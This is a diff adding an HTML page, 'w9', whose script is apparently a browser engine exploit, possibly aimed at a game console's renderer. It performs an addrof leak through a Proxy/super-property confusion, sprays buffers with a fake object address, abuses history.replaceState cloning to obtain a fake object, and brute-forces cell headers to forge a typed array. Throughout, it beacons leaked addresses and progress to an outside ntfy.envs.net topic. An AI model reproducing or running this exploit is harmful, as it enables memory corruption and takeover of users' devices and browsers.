@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>w9</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:12px/1.45 monospace;padding:8px}
+  #big{font:15px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">w9 starting…</div>
+<div id="log"></div>
+<script>
+window.addEventListener("error", function (e) {
+  try {
+    var t = "W9ERR " + (e.message || "?") + " @" + (e.lineno || 0);
+    var i = new Image();
+    i.src = "https://ntfy.envs.net/rmiharg-949beb0e10cc4fa0b3/publish?message=" + encodeURIComponent(t);
+  } catch (x) {}
+});
+// Phase split. The addrof leak allocates a string whose length is corrupted --
+// measured at 16.88 MB on this console -- so it must be gone before the two
+// buffers and the clone are allocated, or the sum exceeds the renderer's heap.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "W9 " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[W9] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function hx(a) { return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0"); }
+
+  var hdr = new Float64Array(1), hb = new Uint8Array(hdr.buffer);
+  function header(sid, indexing, type, flags, state) {
+    hb[0] = sid & 0xff; hb[1] = (sid >>> 8) & 0xff; hb[2] = 0; hb[3] = 0;
+    hb[4] = indexing & 0xff; hb[5] = type & 0xff; hb[6] = flags & 0xff; hb[7] = state & 0xff;
+    return hdr[0];
+  }
+
+  var qs = new URLSearchParams(location.search);
+  var BUF = parseInt(qs.get("b"), 0) || 0x200000;
+  var CLEN = parseInt(qs.get("clen"), 0) || 0x10000;
+
+  // fakeHost must outlive the phases: it is the cell we aim at.
+  var fakeHost = { q0: header(0x80, 0, 0x2c, 6, 1), q1: 1.1, q2: 1.1, q3: { keep: 0x41414141 } };
+  var hostAddr = null;
+
+  send("START ua=" + navigator.userAgent.slice(0, 55) + " buf=0x" + BUF.toString(16) +
+    " clen=0x" + CLEN.toString(16));
+  show("w9 phase 1: addrof…");
+
+  // ---- phase 1: leak, then let go of everything -------------------------
+  function phase1() {
+    var s = null, sym = null, scope = null, getter = null;
+    try {
+      class Leaker { leak() { return super.foo; } }
+      Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, r) { return r; } });
+      var leakFn = Leaker.prototype.leak;
+      scope = (function () { return leakFn(); })();
+      getter = function () {};
+      for (var i = 0; i < 0x2000; i++) getter[i] = i;
+      getter[0] = fakeHost;
+      Object.defineProperty(scope, "a", { get: getter, configurable: true });
+      sym = Object(scope.a);
+      s = sym.toString();
+      send("LEAK len=" + s.length + " mb=" + (s.length / 1048576).toFixed(2));
+      var view = new DataView(new ArrayBuffer(8));
+      for (var q = 0; q < 4; q++) {
+        var c = s.charCodeAt(7 + q);
+        view.setUint8(q * 2, c & 0xff);
+        view.setUint8(q * 2 + 1, c >> 8);
+      }
+      hostAddr = { lo: view.getUint32(0, true), hi: view.getUint32(4, true) };
+    } catch (e) {
+      send("ADDROF threw=" + e.name + ":" + String(e.message).slice(0, 40));
+      show("w9\naddrof threw");
+      return;
+    } finally {
+      // drop every reference to the big string and its scaffolding
+      s = null; sym = null; scope = null; getter = null;
+    }
+
+    send("HOST 0x" + hx(hostAddr) + " plausible=" +
+      (hostAddr.hi >= 1 && hostAddr.hi <= 0xffff && hostAddr.lo > 0x1000));
+    show("w9 leaked 0x" + hx(hostAddr) + "\nwaiting for GC…");
+    // a couple of turns plus disposable garbage so the string is collected
+    setTimeout(function () {
+      try { var junk = new Array(20000); for (var j = 0; j < 20000; j++) junk[j] = {}; junk = null; } catch (e) {}
+      setTimeout(phase2, 600);
+    }, 400);
+  }
+
+  // ---- phase 2: buffers, graph, clone, sweep ----------------------------
+  function phase2() {
+    var lo = (hostAddr.lo + 0x10) >>> 0;
+    var hi = hostAddr.hi + (lo < hostAddr.lo ? 1 : 0);
+    var fakeAddr = { lo: lo, hi: hi };
+    send("FAKE 0x" + hx(fakeAddr));
+    show("w9 phase 2: buffers…");
+
+    var crafted = null, spray = null, s1 = null, s2 = null, st = null;
+    try {
+      crafted = new Array(CLEN);
+      spray = new Array(CLEN - 3);
+      var i = 0;
+      spray[i++] = BigInt(1);
+      spray[i++] = new ArrayBuffer(BUF);
+      spray[i++] = new ArrayBuffer(BUF);
+      for (; i < spray.length; i++) spray[i] = {};
+      crafted[0] = spray;
+      crafted[1] = {};
+      crafted[2] = crafted;
+      crafted[CLEN - 6] = -64000;
+
+      s1 = new Uint32Array(spray[1]);
+      s2 = new Uint32Array(spray[2]);
+      for (var w = 0; w < s1.length; w += 2) { s1[w] = fakeAddr.lo; s1[w + 1] = fakeAddr.hi; }
+      s2.set(s1);
+      send("BUFFERS filled");
+    } catch (e) {
+      send("BUILD threw=" + e.name + ":" + String(e.message).slice(0, 40));
+      show("w9\nbuild threw");
+      return;
+    }
+
+    try {
+      history.replaceState(crafted, "");
+      st = history.state;
+      history.replaceState(null, "");
+      send("CLONE len=0x" + ((st && st.length) >>> 0).toString(16) + " slot2=" + (st ? typeof st[2] : "null"));
+    } catch (e) {
+      send("CLONE threw=" + e.name + ":" + String(e.message).slice(0, 40));
+      show("w9\nclone threw");
+      return;
+    }
+    crafted = null; spray = null; s1 = null; s2 = null;
+
+    if (!st || typeof st[2] !== "object") { show("w9\nno fake object"); send("VERDICT no-fake-object"); return; }
+    var fake = st[2];
+    if (fake === st) { show("w9\nslot2 is root"); send("VERDICT self-reference"); return; }
+
+    show("w9 sweeping headers…");
+    var types = [0x2c, 0x2b, 0x2d, 0x2a, 0x29, 0x28, 0x2e, 0x30];
+    var found = null, tries = 0;
+    for (var ti = 0; ti < types.length && !found; ti++) {
+      for (var sid = 0x20; sid <= 0x3ff; sid++) {
+        fakeHost.q0 = header(sid, 0, types[ti], 6, 1);
+        tries++;
+        var len = null, bpe = null;
+        try { len = fake.length; } catch (e) { continue; }
+        if (typeof len !== "number") continue;
+        try { bpe = fake.BYTES_PER_ELEMENT; } catch (e) { bpe = undefined; }
+        if (bpe === 1 || bpe === 2 || bpe === 4 || bpe === 8) { found = { sid: sid, type: types[ti], len: len, bpe: bpe }; break; }
+        if ((tries % 64) === 0) show("w9 sweeping… sid=0x" + sid.toString(16));
+      }
+    }
+
+    if (!found) {
+      show("w9\nno header matched in " + tries);
+      send("VERDICT no-match tries=" + tries);
+      send("DONE");
+      return;
+    }
+    send("FOUND sid=0x" + found.sid.toString(16) + " type=0x" + found.type.toString(16) +
+      " len=" + found.len + " bpe=" + found.bpe + " tries=" + tries);
+    show("w9 FOUND sid=0x" + found.sid.toString(16) + "\nbpe=" + found.bpe);
+    send("VERDICT typed-array-found");
+    send("DONE");
+  }
+
+  phase1();
+})();
+</script>
+</body>
+</html>
